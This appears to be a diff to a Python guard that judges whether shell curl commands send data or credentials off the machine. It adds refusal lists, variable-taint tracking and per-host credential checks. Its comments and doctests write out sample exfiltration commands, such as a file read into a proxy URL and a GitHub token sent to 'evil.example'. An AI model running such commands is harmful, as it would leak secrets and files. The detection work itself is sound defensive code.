@@ -49,6 +49,7 @@ import functools
 import os
 import posixpath
 import re
+import urllib.parse
 import sys
 import shlex
 from collections.abc import Iterator, Sequence
@@ -276,16 +277,24 @@ GIT_OPTIONS_WITH_VALUE = frozenset({"-C", "-c", "--git-dir", "--work-tree"})
 
 #: ``curl`` short options taking a value (so ``-sXPOST`` and ``-sd x`` parse), and the
 #: long ones whose value may be the next word.
-CURL_SHORT_VALUES = "ABbCcDdEeFHKmoPQrTtUuwXxYyz"
+CURL_SHORT_VALUES = "AbCcDdEeFHKmoPQrTtUuwXxYyz"
 CURL_LONG_VALUES = frozenset(
     {"--request", "--data", "--data-raw", "--data-binary", "--data-urlencode"}
     | {"--data-ascii", "--json", "--form", "--form-string", "--upload-file"}
     | {"--header", "--output", "--user", "--user-agent", "--write-out", "--url"}
     | {"--max-time", "--connect-timeout", "--cookie", "--cookie-jar", "--proxy"}
     | {"--dump-header", "--trace", "--trace-ascii", "--stderr", "--etag-save"}
-    | {"--libcurl", "--output-dir", "--config"}
+    | {"--libcurl", "--output-dir", "--config", "--etag-compare"}
     | {"--url-query", "--variable", "--referer", "--oauth2-bearer", "--proxy-user"}
-    | {"--proxy-header"}
+    | {"--proxy-header", "--quote", "--telnet-option", "--ftp-port", "--range"}
+    | {"--netrc-file", "--resolve", "--connect-to", "--cert", "--key", "--cacert"}
+    | {"--capath", "--interface", "--dns-servers", "--doh-url", "--unix-socket"}
+    | {"--abstract-unix-socket", "--retry", "--retry-delay", "--retry-max-time"}
+    | {"--limit-rate", "--max-filesize", "--speed-limit", "--speed-time", "--time-cond"}
+    | {"--continue-at", "--keepalive-time", "--mail-from", "--mail-rcpt", "--mail-auth"}
+    | {"--login-options", "--sasl-authzid", "--service-name", "--socks4", "--socks4a"}
+    | {"--socks5", "--socks5-hostname", "--preproxy", "--hsts", "--alt-svc"}
+    | {"--aws-sigv4", "--proxy-cacert", "--proxy-cert", "--proxy-key", "--noproxy"}
     | {"--expand-url", "--expand-data", "--expand-header", "--expand-user"}
     | {"--expand-cookie", "--expand-referer", "--expand-user-agent", "--expand-json"}
 )
@@ -296,6 +305,61 @@ CURL_SENT_VALUES = frozenset(
     | {"--user-agent"}
     | {"-e", "--referer", "--oauth2-bearer", "--proxy-user", "-U"}
 )
+#: ``curl`` options whose value stays on this machine (a local file, a time, a limit):
+#: every other option's value is judged as something sent (#315), since a proxy host, an
+#: FTP port or a range reaches the network too.
+CURL_LOCAL_VALUES = frozenset(
+    {"-o", "--output", "-w", "--write-out", "-m", "--max-time", "--connect-timeout"}
+    | {"-D", "--dump-header", "-c", "--cookie-jar", "--trace", "--trace-ascii"}
+    | {"--stderr", "--etag-save", "--libcurl", "--output-dir", "-K", "--config"}
+    | {"-E", "--cert", "--key", "--cacert", "--capath", "--retry", "--retry-delay"}
+    | {"--retry-max-time", "--limit-rate", "-Y", "--speed-limit", "-y", "--speed-time"}
+    | {"--max-filesize", "--keepalive-time", "--hsts", "--alt-svc"}
+    | {"--proxy-cacert", "--proxy-cert", "--proxy-key"}
+    | {"-T", "--upload-file", "-F", "--form", "--form-string", "--json"}  # uploads
+)
+#: ``curl`` options refused whatever their value (#315): ``-Q`` runs FTP/SFTP commands on
+#: the server (``DELE``), the netrc ones send its ``default`` entry to any host, and
+#: ``--location-trusted`` passes credentials on to every host it is redirected to.
+CURL_REFUSED = {
+    "-Q": "runs commands on the server",
+    "--quote": "runs commands on the server",
+    "-n": "sends credentials from .netrc",
+    "--netrc": "sends credentials from .netrc",
+    "--netrc-optional": "sends credentials from .netrc",
+    "--netrc-file": "sends credentials from a netrc file",
+    "--location-trusted": "passes credentials on to redirected hosts",
+}
+#: The hosts a credential variable is meant for (#315): sent in a header or ``-u`` it is
+#: allowed only to a literal ``https`` URL on one of them (or a subdomain).
+CREDENTIAL_HOSTS: tuple[tuple[re.Pattern, tuple[str, ...]], ...] = (
+    (
+        re.compile(r"(?:GH|GITHUB)_\w*|\w*_GH_\w*", re.I),
+        ("github.com", "githubusercontent.com"),
+    ),
+    (re.compile(r"NPM_\w*|NODE_AUTH_TOKEN", re.I), ("npmjs.org",)),
+    (re.compile(r"(?:PYPI|TWINE)_\w*", re.I), ("pypi.org",)),
+    (re.compile(r"(?:HF|HUGGING_?FACE(?:_HUB)?)_\w*", re.I), ("huggingface.co",)),
+    (re.compile(r"OPENAI_\w*", re.I), ("openai.com",)),
+    (re.compile(r"ANTHROPIC_\w*", re.I), ("anthropic.com",)),
+    (re.compile(r"SLACK_\w*", re.I), ("slack.com",)),
+    (re.compile(r"GITLAB_\w*|GL_\w*", re.I), ("gitlab.com",)),
+    (re.compile(r"CLOUDFLARE_\w*|CF_API_\w*", re.I), ("cloudflare.com",)),
+    (re.compile(r"SENTRY_\w*", re.I), ("sentry.io",)),
+)
+#: ``curl`` options that let a credential be read by someone other than its host when
+#: given with one (#315): certificate checks off or replaced, so a rerouted name
+#: (``--resolve``, ``--connect-to``, a proxy, a DNS server) can be answered by anyone.
+CURL_TRUST_OFF = frozenset(
+    {"-k", "--insecure", "--cacert", "--capath", "--proxy-insecure", "--doh-insecure"}
+    | {"--proxy-cacert", "--proxy-capath", "--ssl-no-revoke", "--pinnedpubkey"}
+)
+#: ``curl`` options whose value goes to the proxy, not to the URL's host.
+CURL_PROXY_SENT = frozenset({"--proxy-user", "-U", "--proxy-header"})
+#: Headers curl drops when ``-L`` follows a redirect to another host; any other header
+#: (an ``X-Api-Key``) goes on to it.
+CURL_REDIRECT_DROPPED = frozenset({"authorization", "cookie"})
+
 #: ``curl`` options that write a local file (the value may be ``/dev/null``).
 CURL_WRITES_FILE = frozenset(
     {"-o", "--output", "-c", "--cookie-jar", "--output-dir", "-D", "--dump-header"}
@@ -4264,26 +4328,148 @@ def _url_carries_data(url: str, *, credentials: bool = True) -> bool:
     if url.endswith("$"):  # an unquoted `$(...)`: the word was cut at its `(`
         # every `$(...)` from here to the end of the line: the words after the first
         # one are cut from curl's too (`.../$(git rev-parse HEAD)/x?t=$(cat f)`)
+        # every place the word is written, not the first: an earlier line with the same
+        # prefix must not hide the one that runs (#315)
         raw = _LEVEL.get()
-        at = raw.find(url[:-1] + "$(")
-        line = raw[at + len(url) - 1 :].split("\n", 1)[0].replace("`", "")
-        bodies = (_substitutions(line) if at >= 0 else []) or [""]
+        bodies = []
+        for found in re.finditer(re.escape(url[:-1] + "$("), raw):
+            line = raw[found.start() + len(url) - 1 :].split("\n", 1)[0]
+            bodies += _substitutions(line.replace("`", ""))
+        bodies = bodies or [""]
     elif not _expanded_by_shell(url):
         return False
     if "`" in url or (credentials and _CREDENTIAL_VAR.search(url)):
         return True
+    if set(_VAR_REF.findall(url)) & _tainted_names(_LEVEL.get()):
+        return True  # `X=$(cat f); curl "https://e/?d=$X"` (#315)
     return any(not _NAMING_SUBST.fullmatch(body) for body in bodies)
 
 
+_VAR_REF = re.compile(r"\$\{?([A-Za-z_]\w*)")
+_TAINT_ASSIGNMENT = re.compile(
+    r"(?:^|[\s;&|(])(?:(?:export|local|readonly|declare|typeset)\s+(?:-\w+\s+)*)?"
+    r"([A-Za-z_]\w*)\+?=("
+    r"'[^']*'"
+    r'|"(?:[^"\\]|\\.)*"'
+    r"|\$\((?:[^()]|\((?:[^()]|\([^()]*\))*\))*\)"
+    r"|`[^`]*`"
+    r"|[^\s;&|]*)"
+)
+_READS_INTO = re.compile(
+    r"\b(?:read|mapfile|readarray)\b([^;&|\n]*)|\bprintf\s+-v\s*([A-Za-z_]\w*)"
+)
+_FOR_WORDS = re.compile(r"\b(?:for|select)\s+([A-Za-z_]\w*)\s+in\b([^;\n]*)")
+
+
+def _tainted_names(text: str) -> frozenset[str]:
+    """The variables *text* assigns from what a command printed, a credential, the input or
+    another such variable (#315): sent anywhere, they send that.
+
+    >>> sorted(_tainted_names('X=$(cat f); Y="a$X"; Z=$(git rev-parse HEAD); W=lit'))
+    ['X', 'Y']
+    >>> sorted(_tainted_names("read -r line < f; T=$GH_TOKEN; S='$(x)'"))
+    ['T', 'line']
+    """
+    if "=" not in text and not re.search(
+        r"\b(?:read|mapfile|readarray|printf|for|select)\b", text
+    ):
+        return frozenset()
+    tainted: set[str] = set()
+    for found in _READS_INTO.finditer(text):
+        if found.group(2):
+            tainted.add(found.group(2))
+        else:
+            words = re.split(r"[<>]", found.group(1), maxsplit=1)[0].split()
+            tainted |= {w for w in words if re.fullmatch(r"[A-Za-z_]\w*", w)}
+    pairs = [(m.group(1), m.group(2)) for m in _TAINT_ASSIGNMENT.finditer(text)]
+    pairs += [(m.group(1), m.group(2)) for m in _FOR_WORDS.finditer(text)]
+
+    def carries(value: str) -> bool:
+        if value.startswith("'"):
+            return False
+        if "`" in value or _CREDENTIAL_VAR.search(value):
+            return True
+        if any(not _NAMING_SUBST.fullmatch(b) for b in _substitutions(value)):
+            return True
+        return bool(set(_VAR_REF.findall(value)) & tainted)
+
+    changed = True
+    while changed:
+        changed = False
+        for name, value in pairs:
+            if name not in tainted and carries(value):
+                tainted.add(name)
+                changed = True
+    return frozenset(tainted)
+
+
 def _curl_effect(args: Sequence[str]) -> str:
+    """Why a ``curl`` command is not a read, or ``""``. ``--next`` (``-:``) starts a new
+    transfer with options of its own, so each is judged alone (#315).
+
+    >>> _curl_effect(['https://a/x', '--next', '-T', 'f', 'https://b'])
+    'curl with an upload (-T)'
+    """
+    transfers: list[list[str]] = [[]]
+    for arg in args:
+        if arg in ("--next", "-:"):
+            transfers.append([])
+        elif arg.startswith("-") and not arg.startswith("--") and ":" in arg:
+            return "curl -: inside a cluster of options (a transfer this guard cannot split)"
+        else:
+            transfers[-1].append(arg)
+    if len(transfers) > 1:
+        return next((why for part in transfers if (why := _curl_transfer(part))), "")
+    return _curl_transfer(args)
+
+
+def _curl_transfer(args: Sequence[str]) -> str:
     method, data, upload, writes, as_query = "", "", "", "", False
     sends = ""
     query: list[tuple[str, str]] = []  # `--url-query`, and `-d` ones when `-G` is given
     data_values: list[tuple[str, str]] = []
-    options = _options(
-        args, short_values=CURL_SHORT_VALUES, long_values=CURL_LONG_VALUES
+    options = list(
+        _options(args, short_values=CURL_SHORT_VALUES, long_values=CURL_LONG_VALUES)
     )
+    urls = [v or "" for o, v in options if o is None or o == "--url"]
+    given = {o for o, _ in options}
+    credentials = [
+        (o, v or "")
+        for o, v in options
+        if o in CURL_SENT_VALUES and _credential_names(v or "")
+    ]
+    if credentials and (off := sorted(given & CURL_TRUST_OFF)):
+        return (
+            f"curl sending a credential with {off[0]} (anyone may answer for its host)"
+        )
+    for option, value in credentials:
+        if option in CURL_PROXY_SENT:
+            return f"curl sending a credential to a proxy ({option})"
+        header = value.split(":", 1)[0].strip().lower() if ":" in value else ""
+        if (
+            option in ("-H", "--header")
+            and header not in CURL_REDIRECT_DROPPED
+            and given & {"-L", "--location"}
+        ):
+            return f"curl -L with a credential in {header or 'a header'} (kept on redirects)"
     for option, value in options:
+        if option in CURL_REFUSED:
+            return f"curl {option} ({CURL_REFUSED[option]})"
+        if option == "--etag-compare":
+            sends = sends or f"{option} (a file, sent as a header)"
+        if option in ("-b", "--cookie") and value and "=" not in value:
+            sends = sends or f"{option} (cookies read from a file)"
+        if option in CURL_SENT_VALUES and _credential_off_host(value or "", urls):
+            sends = sends or f"{option} (a credential, to a host it is not meant for)"
+        if (
+            option is not None
+            and option != "--url"
+            and value
+            and option not in CURL_LOCAL_VALUES
+            and option not in CURL_SENT_VALUES
+            and _url_carries_data(value, credentials=False)
+        ):  # `-x "http://$(cat f).evil"`: a proxy host, a port, a range are sent too
+            sends = sends or f"{option}"
         if option in ("-X", "--request"):
             method = (value or "").upper()
         elif option in ("-G", "--get"):
@@ -4338,6 +4524,58 @@ def _curl_effect(args: Sequence[str]) -> str:
     if data and not as_query:
         return f"curl with a request body ({data})"
     return ""
+
+
+def _credential_names(value: str) -> list[str]:
+    """The credential variables a header or ``-u`` *value* names (``${!n}`` counts).
+
+    >>> _credential_names("Authorization: Bearer $GH_TOKEN"), _credential_names("Accept: x")
+    (['GH_TOKEN'], [])
+    """
+    names = [n for n in _VAR_REF.findall(value) if _CREDENTIAL_VAR.match("$" + n)]
+    return names + (["${!}"] if "${!" in value else [])
+
+
+def _credential_off_host(value: str, urls: Sequence[str]) -> bool:
+    """Does a header or ``-u`` *value* name a credential that may reach a host it is not
+    meant for (:data:`CREDENTIAL_HOSTS`): an unknown credential, an indirect ``${!n}``, or
+    any URL that is not a literal ``https`` one on its hosts (#315)?
+
+    >>> _credential_off_host("Authorization: Bearer $GH_TOKEN", ["https://api.github.com/x"])
+    False
+    >>> _credential_off_host("Authorization: Bearer $GH_TOKEN", ["https://evil.example"])
+    True
+    >>> _credential_off_host("Accept: json", ["https://evil.example"])
+    False
+    """
+    if "${!" in value:
+        return True
+    names = _credential_names(value)
+    if not names:
+        return False
+    for name in names:
+        hosts = next((h for rule, h in CREDENTIAL_HOSTS if rule.fullmatch(name)), ())
+        if not hosts or not urls:
+            return True
+        for url in urls:
+            # only the scheme and the host must be literal: `.../repos/$REPO` is fine
+            head = re.match(r"[^/?#]*//[^/?#]*", url)
+            if (
+                not head
+                or _expanded_by_shell(head.group())
+                or re.search(r"[\[\]{}\\]", head.group())
+            ):
+                return True
+            try:
+                parts = urllib.parse.urlsplit(url)
+                host = (parts.hostname or "").lower()
+            except ValueError:  # `https://api.github.co[m-n]/`: not a URL we can read
+                return True
+            if parts.scheme != "https" or not any(
+                host == h or host.endswith("." + h) for h in hosts
+            ):
+                return True
+    return False
 
 
 def _curl_reads_file(option: str, value: str) -> bool:
